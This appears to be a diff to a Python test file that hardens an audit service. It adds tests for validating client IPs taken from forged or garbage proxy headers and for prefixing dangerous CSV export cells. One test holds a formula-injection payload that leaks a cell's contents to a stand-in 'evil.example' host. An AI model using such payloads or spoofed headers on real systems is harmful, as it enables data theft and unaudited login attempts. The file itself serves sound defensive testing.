@@ -1,7 +1,9 @@
 """Audit-trail forensics, CSV export, and the HTTP error envelope.
 
-The audit row's ``ip_address`` is an ``INET`` column filled from the client's
-``X-Forwarded-For``; a value Postgres rejects fails the whole audited write. The
+The audit row's ``ip_address`` is an ``INET`` column filled from proxy headers
+(``X-Real-IP``, then the proxy-appended ``X-Forwarded-For`` hop, then the socket
+peer); a value Postgres rejects would fail the whole audited write, so every
+candidate is validated. The
 CSV export goes to compliance staff who open it in spreadsheet software. Error
 responses must always use the ``{success, data, meta, error}`` envelope.
 """
@@ -48,16 +50,12 @@ def test_serialize_ip_keeps_usable_addresses(raw: str | None, expected: str | No
     assert audit_service._serialize_ip(raw) == expected
 
 
-@pytest.mark.xfail(
-    strict=True,
-    reason="BUG: _serialize_ip passes any string through. A client-supplied "
-    "'X-Forwarded-For: garbage' (Nginx appends, so the left-most hop stays the "
-    "client's) reaches the INET column and Postgres rejects the INSERT, so every "
-    "audited write on that request fails - including the commit=True "
-    "auth.login_failed row, letting brute-force attempts go unaudited.",
+@pytest.mark.parametrize(
+    "raw", ["not-an-ip", "<script>", "1.2.3.4.5", "999.1.1.1", "fe80::1%eth0", "x, 10.0.0.1"]
 )
-@pytest.mark.parametrize("raw", ["not-an-ip", "<script>", "1.2.3.4.5", "999.1.1.1"])
 def test_serialize_ip_drops_values_inet_would_reject(raw: str) -> None:
+    """A garbage X-Forwarded-For must not reach the INET column (it would fail
+    every audited write on the request, including the auth.login_failed row)."""
     assert audit_service._serialize_ip(raw) is None
 
 
@@ -67,9 +65,34 @@ def _request(headers: dict[str, str], host: str | None = "198.51.100.9"):
     )
 
 
-def test_client_ip_prefers_left_most_forwarded_hop() -> None:
-    req = _request({"X-Forwarded-For": "203.0.113.7, 10.0.0.1"})
+def test_client_ip_prefers_proxy_set_real_ip() -> None:
+    """Host Nginx overwrites X-Real-IP with $remote_addr; the client cannot forge it."""
+    req = _request({"X-Real-IP": "203.0.113.7", "X-Forwarded-For": "1.1.1.1, 203.0.113.7"})
     assert _client_ip(req) == "203.0.113.7"  # type: ignore[arg-type]
+
+
+def test_client_ip_uses_the_proxy_appended_forwarded_hop() -> None:
+    """Nginx appends to X-Forwarded-For, so only the right-most hop is trusted."""
+    req = _request({"X-Forwarded-For": "1.1.1.1, 203.0.113.7"})
+    assert _client_ip(req) == "203.0.113.7"  # type: ignore[arg-type]
+
+
+@pytest.mark.parametrize(
+    "headers",
+    [
+        {"X-Forwarded-For": "garbage"},
+        {"X-Forwarded-For": "203.0.113.7, garbage"},
+        {"X-Real-IP": "<script>", "X-Forwarded-For": "unknown"},
+        {"X-Real-IP": ""},
+    ],
+)
+def test_client_ip_falls_back_to_peer_on_garbage_headers(headers: dict[str, str]) -> None:
+    assert _client_ip(_request(headers)) == "198.51.100.9"  # type: ignore[arg-type]
+    assert _client_ip(_request(headers, host=None)) is None  # type: ignore[arg-type]
+
+
+def test_client_ip_drops_a_non_ip_peer() -> None:
+    assert _client_ip(_request({}, host="testclient")) is None  # type: ignore[arg-type]
 
 
 def test_client_ip_falls_back_to_socket_peer() -> None:
@@ -180,19 +203,74 @@ async def test_export_writes_header_and_one_row_per_entry() -> None:
     assert rows[2][2] == "" and rows[2][3] == "" and rows[2][4] == ""
 
 
-@pytest.mark.xfail(
-    strict=True,
-    reason="BUG: CSV/formula injection. export_csv writes attacker-controlled cells "
-    "(User-Agent from any failed login, emails, JSON values) verbatim; a cell "
-    "starting with = + - @ runs as a formula when a manager opens the export.",
-)
 async def test_export_neutralises_spreadsheet_formulas() -> None:
+    """OWASP CSV injection: attacker-controlled cells must not start a formula."""
     payload = '=HYPERLINK("http://evil.example/?d="&A1,"click")'
     entry = _entry(actor_id=None, actor_role=None, action="auth.login_failed",
                    user_agent=payload)
     text = await audit_service.export_csv(ExportSession([(entry, None, None, None)]))
     cells = [c for row in csv.reader(io.StringIO(text)) for c in row]
-    assert not any(c[:1] in {"=", "+", "-", "@"} for c in cells)
+    assert not any(c[:1] in {"=", "+", "-", "@", "\t", "\r"} for c in cells)
+    assert "'" + payload in cells
+
+
+@pytest.mark.parametrize("prefix", ["=", "+", "-", "@", "\t", "\r"])
+async def test_export_prefixes_every_dangerous_cell(prefix: str) -> None:
+    entry = _entry(user_agent=f"{prefix}cmd", action=f"{prefix}x")
+    text = await audit_service.export_csv(
+        ExportSession([(entry, f"{prefix}a@example.com", None, None)])
+    )
+    row = list(csv.reader(io.StringIO(text)))[1]
+    assert row[3] == f"'{prefix}a@example.com"
+    assert row[5] == f"'{prefix}x"
+    assert row[11] == f"'{prefix}cmd"
+
+
+async def test_export_leaves_ordinary_cells_unchanged() -> None:
+    entry = _entry()
+    text = await audit_service.export_csv(
+        ExportSession([(entry, "boss@example.com", "B", "O")])
+    )
+    row = list(csv.reader(io.StringIO(text)))[1]
+    assert row[0] == str(entry.id)
+    assert row[8] == str({"status": "assigned"})
+    assert row[10] == "203.0.113.7"
+    assert row[11] == "Mozilla/5.0"
+
+
+def test_failed_login_is_audited_despite_a_garbage_forwarded_header(
+    client: TestClient,
+) -> None:
+    """The auth.login_failed row must commit with a NULL ip, not fail the request."""
+    from app.core.redis_client import get_redis
+
+    class _Redis:
+        async def get(self, _key: str) -> None:
+            return None
+
+        async def incr(self, _key: str) -> int:
+            return 1
+
+        async def expire(self, _key: str, _seconds: int) -> None:
+            return None
+
+    db = FakeSession(None)
+
+    async def _db():
+        yield db
+
+    app.dependency_overrides[get_db] = _db
+    app.dependency_overrides[get_redis] = lambda: _Redis()
+    resp = client.post(
+        "/api/v1/auth/login",
+        json={"email": "nobody@example.com", "password": "wrong-password"},
+        headers={"X-Forwarded-For": "garbage", "X-Real-IP": "also garbage"},
+    )
+    assert resp.status_code == 401
+    rows = [o for o in db.added if getattr(o, "action", None) == "auth.login_failed"]
+    assert len(rows) == 1
+    assert rows[0].ip_address is None  # TestClient's peer is "testclient", not an IP
+    assert db.commits == 1
 
 
 # --------------------------------------------------------------------------- #
